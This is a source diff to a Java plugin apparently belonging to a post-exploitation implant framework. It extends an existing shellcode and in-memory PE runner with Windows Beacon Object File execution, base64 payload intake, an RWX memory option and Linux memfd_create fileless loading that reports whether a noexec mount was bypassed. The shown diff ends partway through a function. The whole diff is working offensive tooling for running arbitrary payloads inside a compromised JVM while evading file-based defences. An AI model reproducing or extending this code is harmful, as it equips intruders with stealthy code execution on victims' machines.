@@ -28,6 +28,9 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
     private static final int HLP_MODE_PROBE = 1;
     private static final int HLP_MODE_SHELLCODE = 2;
     private static final int HLP_MODE_PE = 3;
+    private static final int HLP_MODE_BOF = 4;
+    private static final int HLP_SEC_FLAG_STRICT_WX = 1;
+    private static final int HLP_SEC_FLAG_ALLOW_RWX = 2;
     private static final int MAX_COMBINED_OUTPUT_BYTES = 160 * 1024;
     private static final int MAX_FILE_PAYLOAD_BYTES = 16 * 1024 * 1024;
     private static final int DEFAULT_TIMEOUT_MS = 10000;
@@ -66,6 +69,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
     private final Map helperSlots;
     private volatile File stagedHelperFile;
     private volatile String stagedHelperSha;
+    private volatile byte[] stagedHelperBytes;
 
     // Worker roles: 1 = stream drain, 2 = process wait, 3 = timeout watchdog
     private final int role;
@@ -233,6 +237,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         }
         stagedHelperFile = null;
         stagedHelperSha = null;
+        stagedHelperBytes = null;
     }
 
     private synchronized boolean hasAnyStagedHelper() {
@@ -272,6 +277,10 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
             }
             if ("exec_pe".equals(action)) {
                 handleExecPE(args, out);
+                return;
+            }
+            if ("exec_bof".equals(action)) {
+                handleExecBOF(args, out);
                 return;
             }
             if ("inspect_pe_file".equals(action)) {
@@ -350,6 +359,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
                         helperSlots.put(lookupSha, existing);
                         stagedHelperFile = cachedBin;
                         stagedHelperSha = lookupSha;
+                        if (helperBytes != null && helperBytes.length > 0) stagedHelperBytes = helperBytes;
                         return cachedBin;
                     }
                 } else {
@@ -359,7 +369,15 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         }
 
         if (helperBytes == null || helperBytes.length == 0) {
+            helperBytes = stagedHelperBytes;
+        }
+        if (helperBytes == null || helperBytes.length == 0) {
             setErr(out, "helper_not_available", "helper_bytes required to stage isolated native helper");
+            return null;
+        }
+        actualSha = sha256Hex(helperBytes).toLowerCase();
+        if (helperSha.length() > 0 && !helperSha.equalsIgnoreCase(actualSha)) {
+            setErr(out, "digest_mismatch", "native helper sha256 mismatch");
             return null;
         }
 
@@ -435,7 +453,67 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         }
         stagedHelperFile = bin;
         stagedHelperSha = actualSha;
+        stagedHelperBytes = helperBytes;
         return bin;
+    }
+
+    private Object[] resolveHelperExecTarget(Map args, Map out) throws Exception {
+        String normOs = normalizeOs(System.getProperty("os.name", ""));
+        String loadMode = argString(args, "memory_load_mode", "auto").trim().toLowerCase(Locale.ENGLISH);
+        if (loadMode.length() == 0) loadMode = "auto";
+        boolean ffmAvail = isFfmNativeAccessAvailable();
+        out.put("ffm_available", ffmAvail ? "1" : "0");
+
+        String reqStaging = argString(args, "staging_dir", "").trim();
+        if (reqStaging.length() == 0) {
+            reqStaging = argString(args, "staging_path", "").trim();
+        }
+        String checkedStaging = null;
+        if (reqStaging.length() > 0) {
+            checkedStaging = resolveStagingPath(args, out);
+            if (checkedStaging == null) {
+                return null;
+            }
+        }
+
+        if ("linux".equals(normOs) && ("auto".equals(loadMode) || "memfd".equals(loadMode))) {
+            byte[] helperBytes = args.get("helper_bytes") instanceof byte[] ? (byte[]) args.get("helper_bytes") : stagedHelperBytes;
+            String helperSha = argString(args, "helper_sha256", "").trim().toLowerCase();
+            if (helperBytes != null && helperBytes.length > 0) {
+                String actualSha = sha256Hex(helperBytes).toLowerCase();
+                if (helperSha.length() > 0 && !helperSha.equalsIgnoreCase(actualSha)) {
+                    setErr(out, "digest_mismatch", "native helper sha256 mismatch");
+                    return null;
+                }
+                stagedHelperSha = actualSha;
+                stagedHelperBytes = helperBytes;
+
+                int fd = createHelperMemfd(helperBytes);
+                if (fd >= 0) {
+                    String staging = checkedStaging != null ? checkedStaging : resolveStagingPath(args, new LinkedHashMap());
+                    boolean bypassed = staging != null && isLinuxNoExec(new File(staging));
+                    String pid = detectSelfPid();
+                    String procPath = pid.length() > 0 ? ("/proc/" + pid + "/fd/" + fd) : ("/proc/self/fd/" + fd);
+                    out.put("load_method", "memfd");
+                    out.put("memfd_fd", String.valueOf(fd));
+                    out.put("noexec_bypassed", bypassed ? "1" : "0");
+                    return new Object[]{procPath, new Integer(fd)};
+                }
+            } else if ("memfd".equals(loadMode)) {
+                setErr(out, "helper_not_available", "helper_bytes required for memfd helper execution");
+                return null;
+            }
+            if ("memfd".equals(loadMode)) {
+                setErr(out, "memfd_syscall_unavailable", "memfd_create requires FFM (JDK 22+ with --enable-native-access) or active JNA on Linux");
+                return null;
+            }
+        }
+
+        File bin = ensureHelperStaged(args, out);
+        if (bin == null) return null;
+        out.put("load_method", "disk");
+        out.put("noexec_bypassed", "0");
+        return new Object[]{bin.getPath(), new Integer(-1)};
     }
 
     private void handleProbe(Map args, Map out) throws Exception {
@@ -464,11 +542,13 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         out.put("helper_staged", hasStaged ? "1" : "0");
 
         if (isTrue(argString(args, "verify_helper", "0")) || args.get("helper_bytes") instanceof byte[]) {
-            File bin = ensureHelperStaged(args, out);
-            if (bin == null) return;
-            runHelperFrame(bin, HLP_MODE_PROBE, 0, 0, new byte[0], new byte[0], 5000, out);
-            out.put("helper_path", bin.getPath());
-            out.put("helper_sha256", stagedHelperSha);
+            Object[] execTarget = resolveHelperExecTarget(args, out);
+            if (execTarget == null) return;
+            int memfdFd = ((Integer) execTarget[1]).intValue();
+            runHelperFrameV2((String) execTarget[0], memfdFd, HLP_MODE_PROBE, 0, 0,
+                    new byte[0], new byte[0], new byte[0], new byte[0], new byte[0], 0, 5000, out);
+            out.put("helper_path", (String) execTarget[0]);
+            out.put("helper_sha256", stagedHelperSha != null ? stagedHelperSha : "");
             out.put("helper_staged", "1");
         }
     }
@@ -494,12 +574,14 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
 
         byte[] payload = resolvePayload(args, out);
         if (payload == null) return;
-        File bin = ensureHelperStaged(args, out);
-        if (bin == null) return;
+        Object[] execTarget = resolveHelperExecTarget(args, out);
+        if (execTarget == null) return;
         int entryOffset = parseInt(argString(args, "entry_offset", "0"), 0);
         byte[] argBytes = args.get("arg_bytes") instanceof byte[] ? (byte[]) args.get("arg_bytes") : utf8Bytes(argString(args, "arg_text", ""));
         int timeoutMs = parseTimeoutMs(argString(args, "timeout_ms", ""));
-        runHelperFrame(bin, HLP_MODE_SHELLCODE, 0, entryOffset, payload, argBytes, timeoutMs, out);
+        int memfdFd = ((Integer) execTarget[1]).intValue();
+        runHelperFrameV2((String) execTarget[0], memfdFd, HLP_MODE_SHELLCODE, 0, entryOffset,
+                payload, argBytes, new byte[0], new byte[0], new byte[0], 0, timeoutMs, out);
         out.put("execution_mode", "helper");
         out.put("payload_bytes", String.valueOf(payload.length));
     }
@@ -615,20 +697,49 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         }
         byte[] payload = resolvePayload(args, out);
         if (payload == null) return;
-        File bin = ensureHelperStaged(args, out);
-        if (bin == null) return;
+        Object[] execTarget = resolveHelperExecTarget(args, out);
+        if (execTarget == null) return;
         String exportName = argString(args, "export_name", "").trim();
         String argText = argString(args, "arg_text", "");
         byte[] argBytes = exportName.length() > 0 ? utf8Bytes(exportName) : new byte[0];
+        byte[] cmdlineBytes = argText.length() > 0 ? utf8Bytes(argText) : new byte[0];
         int flags = exportName.length() > 0 ? 2 : 0;
+        int secFlags = isTrue(argString(args, "allow_rwx", "0")) ? HLP_SEC_FLAG_ALLOW_RWX : HLP_SEC_FLAG_STRICT_WX;
         int timeoutMs = parseTimeoutMs(argString(args, "timeout_ms", ""));
-        runHelperFrame(bin, HLP_MODE_PE, flags, 0, payload, argBytes, timeoutMs, out);
+        int memfdFd = ((Integer) execTarget[1]).intValue();
+        runHelperFrameV2((String) execTarget[0], memfdFd, HLP_MODE_PE, flags, 0,
+                payload, argBytes, cmdlineBytes, new byte[0], new byte[0], secFlags, timeoutMs, out);
         out.put("execution_mode", "helper");
         out.put("payload_bytes", String.valueOf(payload.length));
-        if (argText.length() > 0) {
-            out.put("arg_text_supported", "0");
-            out.put("arg_text_note", "Helper v1 PE mode only carries export_name in the arg frame; PE command-line arg_text is not forwarded to the PE entrypoint");
+        out.put("arg_text_supported", "1");
+    }
+
+    private void handleExecBOF(Map args, Map out) throws Exception {
+        String targetOs = normalizeOs(System.getProperty("os.name", ""));
+        if (!"windows".equals(targetOs)) {
+            setErr(out, "unsupported_platform", "COFF/BOF execution requires a Windows target JVM (detected: " + targetOs + ")");
+            return;
         }
+        if (!(args.get("payload") instanceof byte[]) && args.get("bof_bytes") instanceof byte[]) {
+            args = new LinkedHashMap(args);
+            args.put("payload", args.get("bof_bytes"));
+        }
+        byte[] payload = resolvePayload(args, out);
+        if (payload == null) return;
+        Object[] execTarget = resolveHelperExecTarget(args, out);
+        if (execTarget == null) return;
+        String bofEntry = argString(args, "bof_entry", argString(args, "entry", "go")).trim();
+        if (bofEntry.length() == 0) bofEntry = "go";
+        byte[] bofEntryBytes = utf8Bytes(bofEntry);
+        byte[] bofArgsBytes = resolveBofArgs(args);
+        int secFlags = isTrue(argString(args, "allow_rwx", "0")) ? HLP_SEC_FLAG_ALLOW_RWX : HLP_SEC_FLAG_STRICT_WX;
+        int timeoutMs = parseTimeoutMs(argString(args, "timeout_ms", ""));
+        int memfdFd = ((Integer) execTarget[1]).intValue();
+        runHelperFrameV2((String) execTarget[0], memfdFd, HLP_MODE_BOF, 0, 0,
+                payload, new byte[0], new byte[0], bofEntryBytes, bofArgsBytes, secFlags, timeoutMs, out);
+        out.put("execution_mode", "helper");
+        out.put("bof_entry", bofEntry);
+        out.put("payload_bytes", String.valueOf(payload.length));
     }
 
     private byte[] resolvePayload(Map args, Map out) throws Exception {
@@ -636,6 +747,15 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
             byte[] p = (byte[]) args.get("payload");
             if (p.length == 0 || p.length > MAX_FILE_PAYLOAD_BYTES) {
                 setErr(out, "payload_too_large", "payload size out of bounds (1.." + MAX_FILE_PAYLOAD_BYTES + ")");
+                return null;
+            }
+            return p;
+        }
+        String b64 = argString(args, "payload_b64", "").trim();
+        if (b64.length() > 0) {
+            byte[] p = decodeBase64Lenient(b64);
+            if (p == null || p.length == 0 || p.length > MAX_FILE_PAYLOAD_BYTES) {
+                setErr(out, "invalid_argument", "invalid payload_b64");
                 return null;
             }
             return p;
@@ -683,9 +803,24 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         return null;
     }
 
-    private void runHelperFrame(File bin, int mode, int flags, int entryOffset, byte[] payload, byte[] argBytes, int timeoutMs, Map out) throws Exception {
-        ProcessBuilder pb = new ProcessBuilder(new String[]{bin.getPath()});
-        Process proc = pb.start();
+    private void runHelperFrameV2(
+            String execPath, int memfdFd, int mode, int flags, int entryOffset,
+            byte[] payload, byte[] argBytes, byte[] cmdlineBytes, byte[] bofEntryBytes, byte[] bofArgsBytes,
+            int secFlags, int timeoutMs, Map out) throws Exception {
+        Process proc;
+        boolean memfdClosed = false;
+        try {
+            ProcessBuilder pb = new ProcessBuilder(new String[]{execPath});
+            proc = pb.start();
+            if (memfdFd >= 0) {
+                closeNativeFdSafe(memfdFd);
+                memfdClosed = true;
+            }
+        } finally {
+            if (memfdFd >= 0 && !memfdClosed) {
+                closeNativeFdSafe(memfdFd);
+            }
+        }
         long deadline = System.currentTimeMillis() + (long) timeoutMs;
 
         ByteArrayOutputStream stdoutBuf = new ByteArrayOutputStream();
@@ -711,17 +846,39 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
 
         OutputStream stdin = proc.getOutputStream();
         try {
-            byte[] hdr = new byte[20];
-            hdr[0] = 'R'; hdr[1] = 'T'; hdr[2] = 'H'; hdr[3] = 'P';
-            hdr[4] = 1;
-            hdr[5] = (byte) mode;
-            writeBE16(hdr, 6, flags);
-            writeBE32(hdr, 8, entryOffset);
-            writeBE32(hdr, 12, payload.length);
-            writeBE32(hdr, 16, argBytes.length);
-            stdin.write(hdr);
-            if (payload.length > 0) stdin.write(payload);
-            if (argBytes.length > 0) stdin.write(argBytes);
+            boolean useV2 = (mode == HLP_MODE_BOF) || cmdlineBytes.length > 0 || bofEntryBytes.length > 0 || bofArgsBytes.length > 0 || secFlags != 0;
+            if (!useV2) {
+                byte[] hdr = new byte[20];
+                hdr[0] = 'R'; hdr[1] = 'T'; hdr[2] = 'H'; hdr[3] = 'P';
+                hdr[4] = 1;
+                hdr[5] = (byte) mode;
+                writeBE16(hdr, 6, flags);
+                writeBE32(hdr, 8, entryOffset);
+                writeBE32(hdr, 12, payload.length);
+                writeBE32(hdr, 16, argBytes.length);
+                stdin.write(hdr);
+                if (payload.length > 0) stdin.write(payload);
+                if (argBytes.length > 0) stdin.write(argBytes);
+            } else {
+                byte[] hdr = new byte[36];
+                hdr[0] = 'R'; hdr[1] = 'T'; hdr[2] = 'H'; hdr[3] = 'P';
+                hdr[4] = 2;
+                hdr[5] = (byte) mode;
+                writeBE16(hdr, 6, flags);
+                writeBE32(hdr, 8, entryOffset);
+                writeBE32(hdr, 12, payload.length);
+                writeBE32(hdr, 16, argBytes.length);
+                writeBE32(hdr, 20, bofEntryBytes.length);
+                writeBE32(hdr, 24, bofArgsBytes.length);
+                writeBE32(hdr, 28, cmdlineBytes.length);
+                writeBE32(hdr, 32, secFlags);
+                stdin.write(hdr);
+                if (payload.length > 0) stdin.write(payload);
+                if (argBytes.length > 0) stdin.write(argBytes);
+                if (cmdlineBytes.length > 0) stdin.write(cmdlineBytes);
+                if (bofEntryBytes.length > 0) stdin.write(bofEntryBytes);
+                if (bofArgsBytes.length > 0) stdin.write(bofArgsBytes);
+            }
             stdin.flush();
         } catch (Throwable ignored) {
         } finally {
@@ -758,7 +915,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         String stdoutStr = bytesToUtf8(stdoutBuf.toByteArray());
         String stderrStr = bytesToUtf8(stderrBuf.toByteArray());
         boolean isWin = "windows".equals(normalizeOs(System.getProperty("os.name", "")));
-        boolean isProtocolExit = (exitCode >= 64 && exitCode <= 68);
+        boolean isProtocolExit = (exitCode >= 64 && exitCode <= 70);
         boolean crashed;
         if (timedOut || isProtocolExit) {
             crashed = false;
@@ -824,6 +981,8 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         if (exitCode == 66) return "invalid_payload";
         if (exitCode == 67) return "mem_protect";
         if (exitCode == 68) return "pe_import_failed";
+        if (exitCode == 69) return "pe_arch_mismatch";
+        if (exitCode == 70) return "bof_error";
         return "helper_error";
     }
 
@@ -1193,6 +1352,444 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         if (!f.delete()) {
             try { f.deleteOnExit(); } catch (Throwable ignored) {}
         }
+    }
+
+    private int createHelperMemfd(byte[] data) {
+        if (data == null || data.length == 0) return -1;
+        Object host = hostRef;
+        if (host != null) {
+            try {
+                Map ffmArgs = new LinkedHashMap();
+                ffmArgs.put("tool_id", "ffm");
+                ffmArgs.put("tool_action", "create_memfd");
+                Map callArgs = new LinkedHashMap();
+                callArgs.put("bytes", data);
+                callArgs.put("name", "rt-helper");
+                callArgs.put("cloexec", "0");
+                ffmArgs.put("call_args", callArgs);
+                Map ffmOut = new LinkedHashMap();
+                if (host.equals(new Object[]{"tools", "invoke", ffmArgs, ffmOut}) && "1".equals(argString(ffmOut, "ok", "0"))) {
+                    int fd = parseInt(argString(ffmOut, "fd", "-1"), -1);
+                    if (fd >= 0) return fd;
+                }
+            } catch (Throwable ignored) {}
+        }
+        int ffmFd = createMemfdViaFfm(data);
+        if (ffmFd >= 0) return ffmFd;
+        if (host != null) {
+            return createMemfdViaJnaTool(host, data);
+        }
+        return -1;
+    }
+
+    private void closeNativeFdSafe(int fd) {
+        if (fd < 0) return;
+        Object host = hostRef;
+        if (host != null) {
+            try {
+                Map ffmArgs = new LinkedHashMap();
+                ffmArgs.put("tool_id", "ffm");
+                ffmArgs.put("tool_action", "close_fd");
+                Map callArgs = new LinkedHashMap();
+                callArgs.put("fd", String.valueOf(fd));
+                ffmArgs.put("call_args", callArgs);
+                Map ffmOut = new LinkedHashMap();
+                if (host.equals(new Object[]{"tools", "invoke", ffmArgs, ffmOut}) && "1".equals(argString(ffmOut, "ok", "0"))) {
+                    return;
+                }
+            } catch (Throwable ignored) {}
+        }
+        if (closeFdViaFfm(fd)) return;
+        if (host != null) {
+            closeFdViaJnaTool(host, fd);
+        }
+    }
+
+    private static boolean isFfmNativeAccessAvailable() {
+        try {
+            String ver = System.getProperty("java.specification.version", "");
+            if (ver.startsWith("1.")) ver = ver.substring(2);
+            int dot = ver.indexOf('.');
+            if (dot > 0) ver = ver.substring(0, dot);
+            if (parseInt(ver, 8) < 22) return false;
+            Class linkerCls = Class.forName("java.lang.foreign.Linker");
+            linkerCls.getMethod("nativeLinker", new Class[0]).invoke(null, new Object[0]);
+            return true;
+        } catch (Throwable ignored) {
+            return false;
+        }
+    }
+
+    private static int createMemfdViaFfm(byte[] data) {
+        if (!isFfmNativeAccessAvailable()) return -1;
+        Object arena = null;
+        try {
+            Class linkerCls = Class.forName("java.lang.foreign.Linker");
+            Class slCls = Class.forName("java.lang.foreign.SymbolLookup");
+            Class fdCls = Class.forName("java.lang.foreign.FunctionDescriptor");
+            Class vlCls = Class.forName("java.lang.foreign.ValueLayout");
+            Class mlCls = Class.forName("java.lang.foreign.MemoryLayout");
+            Class msCls = Class.forName("java.lang.foreign.MemorySegment");
+            Class arenaCls = Class.forName("java.lang.foreign.Arena");
+            Class allocCls = Class.forName("java.lang.foreign.SegmentAllocator");
+            Class optCls = Class.forName("java.lang.foreign.Linker$Option");
+            Class mhCls = Class.forName("java.lang.invoke.MethodHandle");
+            Class optOptCls = Class.forName("java.util.Optional");
+            Class ofByteCls = Class.forName("java.lang.foreign.ValueLayout$OfByte");
+
+            Object linker = linkerCls.getMethod("nativeLinker", new Class[0]).invoke(null, new Object[0]);
+            Object defLookup = linkerCls.getMethod("defaultLookup", new Class[0]).invoke(linker, new Object[0]);
+            Method findM = slCls.getMethod("find", new Class[]{String.class});
+            Method isPres = optOptCls.getMethod("isPresent", new Class[0]);
+            Method getM = optOptCls.getMethod("get", new Class[0]);
+            Object emptyOpts = Array.newInstance(optCls, 0);
+            Method downcallM = linkerCls.getMethod("downcallHandle", new Class[]{msCls, fdCls, emptyOpts.getClass()});
+            Method invokeM = mhCls.getMethod("invokeWithArguments", new Class[]{Object[].class});
+
+            Object ptrLayout = vlCls.getField("ADDRESS").get(null);
+            Object i32Layout = vlCls.getField("JAVA_INT").get(null);
+            Object i64Layout = vlCls.getField("JAVA_LONG").get(null);
+            Object byteLayout = vlCls.getField("JAVA_BYTE").get(null);
+
+            arena = arenaCls.getMethod("ofConfined", new Class[0]).invoke(null, new Object[0]);
+            Object nameSeg = allocCls.getMethod("allocateFrom", new Class[]{String.class}).invoke(arena, new Object[]{"rt-helper"});
+            int fd = -1;
+            Object memfdOpt = findM.invoke(defLookup, new Object[]{"memfd_create"});
+            if (Boolean.TRUE.equals(isPres.invoke(memfdOpt, new Object[0]))) {
+                Object[] argL = (Object[]) Array.newInstance(mlCls, 2);
+                argL[0] = ptrLayout;
+                argL[1] = i32Layout;
+                Object desc = fdCls.getMethod("of", new Class[]{mlCls, argL.getClass()}).invoke(null, new Object[]{i32Layout, argL});
+                Object mh = downcallM.invoke(linker, new Object[]{getM.invoke(memfdOpt, new Object[0]), desc, emptyOpts});
+                fd = ((Number) invokeM.invoke(mh, new Object[]{new Object[]{nameSeg, new Integer(0)}})).intValue();
+            } else {
+                Object sysOpt = findM.invoke(defLookup, new Object[]{"syscall"});
+                if (!Boolean.TRUE.equals(isPres.invoke(sysOpt, new Object[0]))) return -1;
+                long nr = memfdSyscallNr();
+                if (nr < 0L) return -1;
+                Object[] argL = (Object[]) Array.newInstance(mlCls, 3);
+                argL[0] = i64Layout;
+                argL[1] = ptrLayout;
+                argL[2] = i32Layout;
+                Object desc = fdCls.getMethod("of", new Class[]{mlCls, argL.getClass()}).invoke(null, new Object[]{i32Layout, argL});
+                Object mh = downcallM.invoke(linker, new Object[]{getM.invoke(sysOpt, new Object[0]), desc, emptyOpts});
+                fd = ((Number) invokeM.invoke(mh, new Object[]{new Object[]{new Long(nr), nameSeg, new Integer(0)}})).intValue();
+            }
+            if (fd < 0) return -1;
+
+            Object writeOpt = findM.invoke(defLookup, new Object[]{"write"});
+            if (!Boolean.TRUE.equals(isPres.invoke(writeOpt, new Object[0]))) {
+                closeFdViaFfm(fd);
+                return -1;
+            }
+            Object[] wArgL = (Object[]) Array.newInstance(mlCls, 3);
+            wArgL[0] = i32Layout;
+            wArgL[1] = ptrLayout;
+            wArgL[2] = i64Layout;
+            Object wDesc = fdCls.getMethod("of", new Class[]{mlCls, wArgL.getClass()}).invoke(null, new Object[]{i64Layout, wArgL});
+            Object wMh = downcallM.invoke(linker, new Object[]{getM.invoke(writeOpt, new Object[0]), wDesc, emptyOpts});
+            Object bufSeg = allocCls.getMethod("allocateFrom", new Class[]{ofByteCls, byte[].class}).invoke(arena, new Object[]{byteLayout, data});
+            Method sliceM = msCls.getMethod("asSlice", new Class[]{Long.TYPE, Long.TYPE});
+            int off = 0;
+            while (off < data.length) {
+                int rem = data.length - off;
+                Object chunk = off == 0 ? bufSeg : sliceM.invoke(bufSeg, new Object[]{new Long((long) off), new Long((long) rem)});
+                long n = ((Number) invokeM.invoke(wMh, new Object[]{new Object[]{new Integer(fd), chunk, new Long((long) rem)}})).longValue();
+                if (n <= 0L) {
+                    closeFdViaFfm(fd);
+                    return -1;
+                }
+                off += (int) n;
+            }
+            return fd;
+        } catch (Throwable ignored) {
+            return -1;
+        } finally {
+            if (arena != null) {
+                try { Class.forName("java.lang.foreign.Arena").getMethod("close", new Class[0]).invoke(arena, new Object[0]); } catch (Throwable ignored) {}
+            }
+        }
+    }
+
+    private static boolean closeFdViaFfm(int fd) {
+        if (!isFfmNativeAccessAvailable()) return false;
+        try {
+            Class linkerCls = Class.forName("java.lang.foreign.Linker");
+            Class slCls = Class.forName("java.lang.foreign.SymbolLookup");
+            Class fdCls = Class.forName("java.lang.foreign.FunctionDescriptor");
+            Class vlCls = Class.forName("java.lang.foreign.ValueLayout");
+            Class mlCls = Class.forName("java.lang.foreign.MemoryLayout");
+            Class msCls = Class.forName("java.lang.foreign.MemorySegment");
+            Class optCls = Class.forName("java.lang.foreign.Linker$Option");
+            Class mhCls = Class.forName("java.lang.invoke.MethodHandle");
+            Class optOptCls = Class.forName("java.util.Optional");
+
+            Object linker = linkerCls.getMethod("nativeLinker", new Class[0]).invoke(null, new Object[0]);
+            Object defLookup = linkerCls.getMethod("defaultLookup", new Class[0]).invoke(linker, new Object[0]);
+            Object closeOpt = slCls.getMethod("find", new Class[]{String.class}).invoke(defLookup, new Object[]{"close"});
+            if (!Boolean.TRUE.equals(optOptCls.getMethod("isPresent", new Class[0]).invoke(closeOpt, new Object[0]))) return false;
+            Object emptyOpts = Array.newInstance(optCls, 0);
+            Object i32Layout = vlCls.getField("JAVA_INT").get(null);
+            Object[] argL = (Object[]) Array.newInstance(mlCls, 1);
+            argL[0] = i32Layout;
+            Object desc = fdCls.getMethod("of", new Class[]{mlCls, argL.getClass()}).invoke(null, new Object[]{i32Layout, argL});
+            Object mh = linkerCls.getMethod("downcallHandle", new Class[]{msCls, fdCls, emptyOpts.getClass()})
+                    .invoke(linker, new Object[]{optOptCls.getMethod("get", new Class[0]).invoke(closeOpt, new Object[0]), desc, emptyOpts});
+            mhCls.getMethod("invokeWithArguments", new Class[]{Object[].class}).invoke(mh, new Object[]{new Object[]{new Integer(fd)}});
+            return true;
+        } catch (Throwable ignored) {
+            return false;
+        }
+    }
+
+    private static int createMemfdViaJnaTool(Object host, byte[] data) {
+        String libId = null;
+        String memId = null;
+        try {
+            Map hasArgs = new LinkedHashMap();
+            hasArgs.put("tool_id", "jna");
+            Map hasOut = new LinkedHashMap();
+            if (!host.equals(new Object[]{"tools", "has", hasArgs, hasOut}) || !"1".equals(argString(hasOut, "available", "0"))) {
+                return -1;
+            }
+            Map libArgs = new LinkedHashMap();
+            libArgs.put("tool_id", "jna");
+            libArgs.put("tool_action", "load_library");
+            Map lc = new LinkedHashMap();
+            lc.put("library", "c");
+            libArgs.put("call_args", lc);
+            Map libOut = new LinkedHashMap();
+            if (!host.equals(new Object[]{"tools", "invoke", libArgs, libOut}) || !"1".equals(argString(libOut, "ok", "0"))) {
+                return -1;
+            }
+            libId = argString(libOut, "lib_id", "");
+
+            Map mfArgs = new LinkedHashMap();
+            mfArgs.put("tool_id", "jna");
+            mfArgs.put("tool_action", "get_function");
+            Map mfc = new LinkedHashMap();
+            mfc.put("lib_id", libId);
+            mfc.put("symbol", "memfd_create");
+            mfArgs.put("call_args", mfc);
+            Map mfOut = new LinkedHashMap();
+            int fd = -1;
+            if (host.equals(new Object[]{"tools", "invoke", mfArgs, mfOut}) && "1".equals(argString(mfOut, "ok", "0"))) {
+                String fnId = argString(mfOut, "fn_id", "");
+                List nArgs = new ArrayList();
+                Map a0 = new LinkedHashMap(); a0.put("type", "string"); a0.put("value", "rt-helper"); nArgs.add(a0);
+                Map a1 = new LinkedHashMap(); a1.put("type", "int32"); a1.put("value", "0"); nArgs.add(a1);
+                Map inv = new LinkedHashMap();
+                inv.put("tool_id", "jna");
+                inv.put("tool_action", "invoke");
+                Map ic = new LinkedHashMap();
+                ic.put("fn_id", fnId);
+                ic.put("return_type", "int32");
+                ic.put("native_args", nArgs);
+                inv.put("call_args", ic);
+                Map iOut = new LinkedHashMap();
+                if (host.equals(new Object[]{"tools", "invoke", inv, iOut}) && "1".equals(argString(iOut, "ok", "0"))) {
+                    fd = parseInt(argString(iOut, "result", "-1"), -1);
+                }
+            }
+            if (fd < 0) return -1;
+
+            Map wrFnArgs = new LinkedHashMap();
+            wrFnArgs.put("tool_id", "jna");
+            wrFnArgs.put("tool_action", "get_function");
+            Map wfc = new LinkedHashMap();
+            wfc.put("lib_id", libId);
+            wfc.put("symbol", "write");
+            wrFnArgs.put("call_args", wfc);
+            Map wrFnOut = new LinkedHashMap();
+            if (!host.equals(new Object[]{"tools", "invoke", wrFnArgs, wrFnOut}) || !"1".equals(argString(wrFnOut, "ok", "0"))) {
+                closeFdViaJnaTool(host, fd);
+                return -1;
+            }
+            String wrFnId = argString(wrFnOut, "fn_id", "");
+
+            Map allocArgs = new LinkedHashMap();
+            allocArgs.put("tool_id", "jna");
+            allocArgs.put("tool_action", "alloc");
+            Map ac = new LinkedHashMap();
+            ac.put("size", String.valueOf(data.length));
+            allocArgs.put("call_args", ac);
+            Map allocOut = new LinkedHashMap();
+            if (!host.equals(new Object[]{"tools", "invoke", allocArgs, allocOut}) || !"1".equals(argString(allocOut, "ok", "0"))) {
+                closeFdViaJnaTool(host, fd);
+                return -1;
+            }
+            memId = argString(allocOut, "mem_id", "");
+
+            Map wmArgs = new LinkedHashMap();
+            wmArgs.put("tool_id", "jna");
+            wmArgs.put("tool_action", "write_memory");
+            Map wmc = new LinkedHashMap();
+            wmc.put("mem_id", memId);
+            wmc.put("offset", "0");
+            wmc.put("data", data);
+            wmArgs.put("call_args", wmc);
+            Map wmOut = new LinkedHashMap();
+            if (!host.equals(new Object[]{"tools", "invoke", wmArgs, wmOut}) || !"1".equals(argString(wmOut, "ok", "0"))) {
+                closeFdViaJnaTool(host, fd);
+                return -1;
+            }
+
+            List nArgs = new ArrayList();
+            Map a0 = new LinkedHashMap(); a0.put("type", "int32"); a0.put("value", String.valueOf(fd)); nArgs.add(a0);
+            Map a1 = new LinkedHashMap(); a1.put("type", "pointer"); a1.put("value", memId); nArgs.add(a1);
+            Map a2 = new LinkedHashMap(); a2.put("type", "int64"); a2.put("value", String.valueOf(data.length)); nArgs.add(a2);
+            Map inv = new LinkedHashMap();
+            inv.put("tool_id", "jna");
+            inv.put("tool_action", "invoke");
+            Map ic = new LinkedHashMap();
+            ic.put("fn_id", wrFnId);
+            ic.put("return_type", "int64");
+            ic.put("native_args", nArgs);
+            inv.put("call_args", ic);
+            Map iOut = new LinkedHashMap();
+            if (!host.equals(new Object[]{"tools", "invoke", inv, iOut}) || !"1".equals(argString(iOut, "ok", "0"))) {
+                closeFdViaJnaTool(host, fd);
+                return -1;
+            }
+            long written = -1L;
+            try { written = Long.parseLong(argString(iOut, "result", "-1").trim()); } catch (Throwable ignored) {}
+            if (written != (long) data.length) {
+                closeFdViaJnaTool(host, fd);
+                return -1;
+            }
+            return fd;
+        } catch (Throwable ignored) {
+            return -1;
+        } finally {
+            if (memId != null && memId.length() > 0) {
+                try {
+                    Map fr = new LinkedHashMap(); fr.put("tool_id", "jna"); fr.put("tool_action", "free");
+                    Map fc = new LinkedHashMap(); fc.put("mem_id", memId); fr.put("call_args", fc);
+                    host.equals(new Object[]{"tools", "invoke", fr, new LinkedHashMap()});
+                } catch (Throwable ignored) {}
+            }
+            if (libId != null && libId.length() > 0) {
+                try {
+                    Map rl = new LinkedHashMap(); rl.put("tool_id", "jna"); rl.put("tool_action", "release_library");
+                    Map rc = new LinkedHashMap(); rc.put("lib_id", libId); rl.put("call_args", rc);
+                    host.equals(new Object[]{"tools", "invoke", rl, new LinkedHashMap()});
+                } catch (Throwable ignored) {}
+            }
+        }
+    }
+
+    private static void closeFdViaJnaTool(Object host, int fd) {
+        String libId = null;
+        try {
+            Map libArgs = new LinkedHashMap();
+            libArgs.put("tool_id", "jna");
+            libArgs.put("tool_action", "load_library");
